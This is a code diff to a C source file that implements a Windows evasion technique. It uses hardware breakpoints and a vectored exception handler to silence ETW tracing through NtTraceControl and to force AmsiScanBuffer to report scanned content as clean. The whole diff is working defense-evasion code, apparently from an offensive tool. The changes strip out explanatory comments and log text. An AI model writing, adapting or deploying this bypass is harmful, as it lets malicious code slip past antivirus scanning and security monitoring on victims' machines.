@@ -1,7 +1,6 @@
-// evasion_etw_amsi.c — Patchless ETW/AMSI Bypass via Hardware Breakpoints
+// evasion_etw_amsi.c — Patchless ETW/AMSI Bypass
 // Source: https://github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass
 // License: BSD-3-Clause
-// Technique: VEH + Dr0/Dr1/Dr7 + NtContinue
 #include "global.h"
 
 #if defined(ENABLE_ETW_BYPASS) || defined(ENABLE_AMSI_BYPASS)
@@ -18,7 +17,7 @@ static ULONG VehHandler(PEXCEPTION_POINTERS pExInfo) {
 
 #ifdef ENABLE_ETW_BYPASS
     if (addr == g_pNtTraceControl) {
-        DebugLog("[ETW] Intercepted NtTraceControl — returning immediately");
+        DebugLog("[ETW] Intercepted NtTraceControl");
         ULONG_PTR ret = *(ULONG_PTR*)ctx->Rsp;
         ctx->Rip = ret;
         ctx->Rsp += 8;
@@ -28,9 +27,9 @@ static ULONG VehHandler(PEXCEPTION_POINTERS pExInfo) {
 
 #ifdef ENABLE_AMSI_BYPASS
     if (addr == g_pAmsiScanBuffer) {
-        DebugLog("[AMSI] Intercepted AmsiScanBuffer — forcing AMSI_RESULT_CLEAN");
+        DebugLog("[AMSI] Intercepted AmsiScanBuffer");
         PULONG pResult = *(PULONG*)(ctx->Rsp + 48);
-        *pResult = 0; // AMSI_RESULT_CLEAN
+        *pResult = 0;
         ULONG_PTR ret = *(ULONG_PTR*)ctx->Rsp;
         ctx->Rip = ret;
         ctx->Rsp += 8;
@@ -46,54 +45,41 @@ BOOL SetupPatchlessBypass(BOOL bEtw, BOOL bAmsi) {
     HMODULE hNtDll = GetModuleHandleA("ntdll.dll");
     if (!hNtDll) return FALSE;
 
-    DebugLog("[*] Registering VEH handler for patchless bypass");
     PVOID pHandler = AddVectoredExceptionHandler(1, (PVECTORED_EXCEPTION_HANDLER)VehHandler);
-    if (!pHandler) {
-        DebugLog("[-] AddVectoredExceptionHandler failed");
-        return FALSE;
-    }
+    if (!pHandler) { DebugLog("[-] VEH register failed"); return FALSE; }
 
     CONTEXT ctx = { .ContextFlags = CONTEXT_DEBUG_REGISTERS };
-    if (!GetThreadContext(GetCurrentThread(), &ctx)) {
-        DebugLog("[-] GetThreadContext failed");
-        return FALSE;
-    }
+    if (!GetThreadContext(GetCurrentThread(), &ctx)) return FALSE;
 
     ctx.Dr0 = 0; ctx.Dr1 = 0; ctx.Dr7 = 0;
 
 #ifdef ENABLE_ETW_BYPASS
     if (bEtw) {
         g_pNtTraceControl = GetProcAddress(hNtDll, "NtTraceControl");
-        if (!g_pNtTraceControl) { DebugLog("[-] NtTraceControl not found"); return FALSE; }
+        if (!g_pNtTraceControl) return FALSE;
         ctx.Dr0 = (ULONG_PTR)g_pNtTraceControl;
-        ctx.Dr7 |= 0x1; // Local enable Dr0
-        DebugLog("[+] HW breakpoint set on NtTraceControl (Dr0)");
+        ctx.Dr7 |= 0x1;
+        DebugLog("[+] HW BP on NtTraceControl (Dr0)");
     }
 #endif
 
 #ifdef ENABLE_AMSI_BYPASS
     if (bAmsi) {
         HMODULE hAmsi = LoadLibraryA("amsi.dll");
-        if (!hAmsi) { DebugLog("[-] amsi.dll load failed"); return FALSE; }
+        if (!hAmsi) return FALSE;
         g_pAmsiScanBuffer = GetProcAddress(hAmsi, "AmsiScanBuffer");
-        if (!g_pAmsiScanBuffer) { DebugLog("[-] AmsiScanBuffer not found"); return FALSE; }
+        if (!g_pAmsiScanBuffer) return FALSE;
         ctx.Dr1 = (ULONG_PTR)g_pAmsiScanBuffer;
-        ctx.Dr7 |= 0x4; // Local enable Dr1
-        DebugLog("[+] HW breakpoint set on AmsiScanBuffer (Dr1)");
+        ctx.Dr7 |= 0x4;
+        DebugLog("[+] HW BP on AmsiScanBuffer (Dr1)");
     }
 #endif
 
     PFN_NtContinue pfnNtContinue = (PFN_NtContinue)GetProcAddress(hNtDll, "NtContinue");
-    if (!pfnNtContinue) { DebugLog("[-] NtContinue not found"); return FALSE; }
+    if (!pfnNtContinue) return FALSE;
 
-    DebugLog("[*] Activating HW breakpoints via NtContinue");
     NTSTATUS status = pfnNtContinue(&ctx, FALSE);
-    if (status != 0) {
-        DebugLog("[-] NtContinue failed");
-        return FALSE;
-    }
-
-    return TRUE;
+    return (status == 0);
 }
 
-#endif // ENABLE_ETW_BYPASS || ENABLE_AMSI_BYPASS
+#endif
